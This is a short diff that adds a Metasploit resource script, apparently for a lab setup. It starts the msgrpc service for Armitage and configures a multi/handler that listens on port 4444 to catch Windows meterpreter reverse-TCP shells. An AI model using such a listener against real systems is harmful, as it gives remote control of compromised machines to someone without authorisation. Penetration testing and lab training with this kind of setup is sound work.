@@ -1,0 +1,12 @@
+# handler.rc — multi/handler + msgrpc for Armitage
+setg LHOST 0.0.0.0
+setg LPORT 4444
+
+load msgrpc Pass=labpass
+
+use multi/handler
+set PAYLOAD windows/x64/meterpreter/reverse_tcp
+set LHOST 0.0.0.0
+set LPORT 4444
+set ExitOnSession false
+exploit -j
